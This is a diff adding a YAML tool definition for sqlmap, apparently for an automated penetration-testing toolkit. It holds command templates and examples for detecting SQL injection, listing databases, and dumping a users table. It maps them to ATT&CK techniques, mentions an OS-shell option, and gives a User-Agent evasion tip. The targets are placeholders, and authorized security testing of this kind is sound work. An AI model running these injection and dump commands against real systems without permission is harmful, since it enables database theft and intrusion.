@@ -1,0 +1,25 @@
+name: sqlmap
+purpose: Automated SQL injection detection and exploitation tool.
+binary: sqlmap
+invocations:
+  - description: Test URL for SQL injection
+    template: "sqlmap -u '{url}' --batch --level {level} --risk {risk}"
+    example: "sqlmap -u 'http://target.local/page?id=1' --batch --level 2 --risk 1"
+  - description: Test POST parameter
+    template: "sqlmap -u '{url}' --data='{post_data}' --batch"
+    example: "sqlmap -u 'http://target.local/login' --data='username=admin&password=test' --batch"
+  - description: Enumerate databases
+    template: "sqlmap -u '{url}' --dbs --batch"
+    example: "sqlmap -u 'http://target.local/page?id=1' --dbs --batch"
+  - description: Dump table data
+    template: "sqlmap -u '{url}' -D {database} -T {table} --dump --batch"
+    example: "sqlmap -u 'http://target.local/page?id=1' -D mydb -T users --dump --batch"
+output_parsing: |
+  "parameter 'X' is vulnerable" confirms injection point. Database names listed under "[INFO] fetched databases".
+  Dumped data displayed in table format. Results saved to ~/.sqlmap/output/ by default.
+attack_technique_ids:
+  - T1190     # Exploit Public-Facing Application
+  - T1059.004 # Command and Scripting Interpreter: Unix Shell (for --os-shell)
+notes: Use --batch for non-interactive mode. Add --random-agent to vary User-Agent. Never use on unauthorized targets.
+stage: exploit
+tier: 2
